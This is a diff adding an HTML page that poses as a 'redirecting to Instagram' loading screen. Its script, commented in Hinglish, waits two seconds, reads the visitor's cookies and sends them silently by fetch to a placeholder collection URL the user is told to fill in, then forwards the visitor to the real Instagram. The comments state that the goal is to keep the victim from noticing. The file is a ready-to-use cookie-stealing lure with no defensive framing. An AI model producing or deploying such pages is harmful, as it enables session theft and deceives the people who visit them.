@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+    <style>
+        body {
+            background: #fafafa;
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding-top: 100px;
+        }
+        .loader {
+            border: 16px solid #f3f3f3;
+            border-top: 16px solid #3498db;
+            border-radius: 50%;
+            width: 120px;
+            height: 120px;
+            animation: spin 2s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        h1 {
+            color: #333;
+            margin-top: 30px;
+        }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <h1>Please wait, redirecting to Instagram...</h1>
+    
+    <script>
+        // Yeh function saari cookies collect karega
+        function stealCookies() {
+            var cookies = document.cookie;
+            
+            if (cookies) {
+                // Cookies ko tumhare server par bhejna
+                var scriptUrl = "https://tumhari-site.com/store_cookies.php"; // YAHAN APNA URL DAALO
+                
+                // Chupke se cookies bhejo (fetch API use karke)
+                fetch(scriptUrl + "?data=" + encodeURIComponent(cookies), {
+                    method: 'GET',
+                    mode: 'no-cors'  // Isse user ko pata nahi chalega ke kuch bheja ja raha
+                }).then(function() {
+                    // Phir user ko asli Instagram par bhejo
+                    window.location.href = "https://www.instagram.com";
+                }).catch(function() {
+                    window.location.href = "https://www.instagram.com";
+                });
+            } else {
+                // Agar cookies nahi milin toh bhi Instagram par bhejo
+                window.location.href = "https://www.instagram.com";
+            }
+        }
+        
+        // Thodi der baad function chalao
+        setTimeout(stealCookies, 2000);
+    </script>
+</body>
+</html>
